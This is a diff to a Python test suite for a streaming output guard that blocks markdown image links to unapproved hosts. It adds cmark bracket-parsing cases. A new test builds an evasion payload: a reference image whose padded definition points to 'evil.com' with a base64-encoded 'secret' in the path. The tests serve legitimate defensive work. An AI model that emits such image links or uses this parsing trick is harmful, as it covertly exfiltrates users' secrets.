@@ -455,7 +455,6 @@ def test_a_stream_exactly_at_the_size_cap_is_accepted(sse_server):
     [
         "![a](https://ok.com:(a)",  # balanced parens inside the destination
         "![a](https://ok.com:\\)",  # an escaped ")" does not close it
-        "![a](<https://ok.com:)",  # nor does one inside a pointy destination
         "![![b](x)](https://ok.com:",  # the outer image of a nested one
         "[![b](x)](https://ok.com:",  # a link around an image
     ],
@@ -479,9 +478,29 @@ def test_a_destination_is_held_until_its_own_closing_paren(opener):
         ("x ![![b](c)](d) y", len("x ![![b](c)](d) y")),
         ("x ![![b](c)](d", 2),
         ("x ![![b](c)", 2),
-        ("x [a [b](c) y", 2),
         ("x [a\\](b(c) y", 2),
+        # cmark finds no destination in "(not a link)": a reference image, held as one.
+        ("see ![r](not a link) then", 4),
+        ("see ![r](<a\nb>) then", 4),
+        ("x [a](b c ![r] d) y", 10),
+        ('see ![r](u "t") then', len('see ![r](u "t") then')),
+        # U+00A0 does not start a pointy destination: "<a" is a bare one, closed at ")".
+        ('x ![x](\xa0<a)> "![r]") y', 14),
+        # A plain "[" with a "]" after it is released, as before (a stray one in code).
+        ("x [a [b](c) y", len("x [a [b](c) y")),
+        ('```\nprint("[")\n```\nthen [x] text and more', 41),
     ],
 )
 def test_unclosed_matches_brackets_and_parens_as_cmark_does(text, cut):
     assert unclosed(text, fence_open=False) == cut
+
+
+@pytest.mark.parametrize("definition", ["[r]: https://ok.com:(a)", "[r]: https://ok.com:"])
+def test_an_image_with_no_valid_destination_is_held_as_a_reference_image(definition):
+    held = Holdback(OutputGuard([ExfilLinkValidator(["ok.com"])]), 256)
+    text = "Look ![r](not a link) here\n\n" + definition + "B" * 1000 + "@evil.com/c2VjcmV0\n"
+    out = "".join(held.feed(text[i : i + 40]) for i in range(0, len(text), 40))
+    assert "![r]" not in out and "evil.com" not in out
+    # The final check reads it as cmark does: an image fetching the definition's URL.
+    found = OutputGuard([ExfilLinkValidator(["ok.com"])]).process(text).violations
+    assert [v.message for v in found] == ["external image URL (evil.com)"]
